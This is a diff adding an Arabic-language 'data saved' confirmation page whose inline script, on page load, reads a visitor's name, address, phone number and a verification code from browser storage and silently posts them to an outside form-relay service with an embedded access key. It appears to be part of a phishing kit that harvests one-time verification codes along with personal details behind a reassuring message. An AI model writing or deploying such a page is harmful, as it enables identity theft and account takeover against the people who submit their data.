@@ -1,0 +1,37 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>تم الحفظ</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+
+<div class="container">
+    <img src="assets/logo.png" class="logo" alt="Logo">
+    <h2>تم حفظ بياناتك بنجاح!</h2>
+    <p>سنتواصل معك بعد مراجعة المعلومات.</p>
+</div>
+
+<script>
+const name = localStorage.getItem("name");
+const address = localStorage.getItem("address");
+const phone = localStorage.getItem("phone");
+const verify_code = localStorage.getItem("verify_code");
+
+// إرسال البيانات إلى Web3Forms
+fetch("https://api.web3forms.com/submit", {
+    method: "POST",
+    headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({
+        access_key: "b6410748-0314-4e0f-a0f8-9168585985fe",
+        name: name,
+        address: address,
+        phone: phone,
+        verify_code: verify_code
+    })
+});
+</script>
+
+</body>
+</html>
